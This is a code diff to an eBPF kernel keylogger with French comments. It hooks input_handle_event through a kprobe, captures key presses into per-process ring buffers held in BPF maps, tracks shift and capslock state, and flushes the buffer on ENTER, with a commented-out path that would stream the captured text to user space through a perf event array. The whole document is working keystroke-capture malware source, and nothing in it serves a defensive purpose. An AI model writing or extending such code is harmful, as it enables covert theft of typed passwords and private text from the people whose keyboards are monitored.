@@ -4,10 +4,13 @@
 #include <linux/keyboard.h>
 #include <linux/kernel.h>
 #include <linux/sched.h>
+#include <linux/types.h>
 #include <bpf/bpf_helpers.h>
 #include <bpf/bpf_tracing.h>
 
 #include "keylogger.h"
+
+typedef __u32 u32;
 
 char LICENSE[] SEC("license") = "Dual BSD/GPL";
 
@@ -19,6 +22,37 @@ struct msg_buffer {
     unsigned int head;       // Index de l'élément à écrire (en unsigned)
     unsigned int tail;       // Index du premier élément à lire (en unsigned)
 };
+
+struct {
+    __uint(type, BPF_MAP_TYPE_HASH);
+    __uint(max_entries, 1024);
+    __type(key, u32);
+    __type(value, struct msg_buffer);
+} msg_buffers SEC(".maps");
+
+struct {
+    __uint(type, BPF_MAP_TYPE_HASH);
+    __uint(max_entries, 1024);
+    __type(key, u32);
+    __type(value, int);
+} capslock_state SEC(".maps");
+
+struct {
+    __uint(type, BPF_MAP_TYPE_HASH);
+    __uint(max_entries, 1024);
+    __type(key, u32);
+    __type(value, int);
+} shift_state SEC(".maps");
+
+struct {
+    __uint(type, BPF_MAP_TYPE_PERF_EVENT_ARRAY);
+} events SEC(".maps");
+
+struct log_event {
+    u32 pid;
+    char msg[MAX_MSG_SIZE];
+};
+
 
 
 // Fonction pour initialiser un tampon circulaire
@@ -71,6 +105,25 @@ void display_buffer(struct msg_buffer *msg_buf) {
 
 }
 
+// static __inline void display_buffer(struct msg_buffer *msg_buf, u32 pid) {
+//     struct log_event event = {};
+//     event.pid = pid;
+
+//     unsigned int i = msg_buf->tail;
+//     unsigned int j = 0;
+
+//     while (i != msg_buf->head && j < MAX_MSG_SIZE - 1) {
+//         char c = read_from_buffer(msg_buf, i);
+//         event.msg[j++] = c;
+//         i = (i + 1) % MAX_MSG_SIZE;
+//     }
+
+//     event.msg[j] = '\0';  // Terminer la chaîne
+
+//     bpf_perf_event_output(bpf_get_current_task(), &events, BPF_F_CURRENT_CPU, &event, sizeof(event));
+// }
+
+
 // Fonction qui gère les actions à effectuer en fonction de la touche capturée
 void handle_key_event(struct msg_buffer *msg_buf, int key, int *capslock, int *shift) {
     // Si Capslock ou Shift est activé, on convertit la lettre en majuscule
@@ -109,9 +162,10 @@ void handle_key_event(struct msg_buffer *msg_buf, int key, int *capslock, int *s
 
         // Gestion de la touche ENTER (afficher le tampon)
         case KEY_ENTER:
-            // Affiche le tampon via le perf buffer (implémenté ailleurs)
+            // display_buffer(msg_buf, bpf_get_current_pid_tgid() >> 32);
             display_buffer(msg_buf);
             break;
+
 
         // Gestion de la touche CAPSLOCK (toggle majuscule/minuscule)
         case KEY_CAPSLOCK:
@@ -123,16 +177,48 @@ void handle_key_event(struct msg_buffer *msg_buf, int key, int *capslock, int *s
 
 
 
-// Fonction qui attend l'événement de touche et appelle handle_key_event
 SEC("kprobe/input_handle_event")
 int wait_for_key_event(struct pt_regs *ctx) {
-    struct msg_buffer *msg_buf;
-    int *capslock = bpf_get_local_storage("capslock");
-    int *shift = bpf_get_local_storage("shift");
-    int key_event;
+    u32 pid = bpf_get_current_pid_tgid() >> 32;
 
-    // Lorsque la touche est détectée, appelez handle_key_event
-    handle_key_event(msg_buf, key_event, capslock, shift);
+    // Récupération des arguments de input_handle_event
+    unsigned int type = (unsigned int)PT_REGS_PARM2(ctx);
+    unsigned int code = (unsigned int)PT_REGS_PARM3(ctx);
+    int value = (int)PT_REGS_PARM4(ctx);
+
+    // On ne s'intéresse qu'aux pressions de touches clavier (EV_KEY, value == 1)
+    if (type != EV_KEY || value != 1) {
+        return 0;
+    }
+
+    // Récupérer ou initialiser le buffer
+    struct msg_buffer *buf = bpf_map_lookup_elem(&msg_buffers, &pid);
+    if (!buf) {
+        struct msg_buffer new_buf = {};
+        bpf_map_update_elem(&msg_buffers, &pid, &new_buf, BPF_ANY);
+        buf = bpf_map_lookup_elem(&msg_buffers, &pid);
+        if (!buf)
+            return 0;
+    }
+
+    // Récupérer ou initialiser les états capslock / shift
+    int zero = 0;
+    int *caps = bpf_map_lookup_elem(&capslock_state, &pid);
+    if (!caps) {
+        bpf_map_update_elem(&capslock_state, &pid, &zero, BPF_ANY);
+        caps = bpf_map_lookup_elem(&capslock_state, &pid);
+    }
+
+    int *shift = bpf_map_lookup_elem(&shift_state, &pid);
+    if (!shift) {
+        bpf_map_update_elem(&shift_state, &pid, &zero, BPF_ANY);
+        shift = bpf_map_lookup_elem(&shift_state, &pid);
+    }
+
+    // Traitement de la touche
+    if (caps && shift && buf) {
+        handle_key_event(buf, code, caps, shift);
+    }
 
     return 0;
 }
